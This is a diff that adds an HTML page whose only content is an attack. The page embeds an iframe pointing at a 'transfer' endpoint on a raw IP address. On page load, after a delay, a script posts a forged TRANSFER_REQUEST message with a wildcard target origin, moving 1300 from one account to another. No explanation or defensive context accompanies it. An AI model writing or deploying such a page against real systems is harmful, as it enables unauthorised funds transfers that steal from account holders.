@@ -1,0 +1,20 @@
+<html>
+<body>
+
+<iframe id="bank" src="https://95.111.240.84/transfer"></iframe>
+
+<script>
+setTimeout(function(){
+
+document.getElementById("bank").contentWindow.postMessage({
+  type: "TRANSFER_REQUEST",
+  from_account: "ACCT-0005",
+  to_account: "ACCT-588960",
+  amount: 1300
+},"*");
+
+},2000)
+</script>
+
+</body>
+</html>
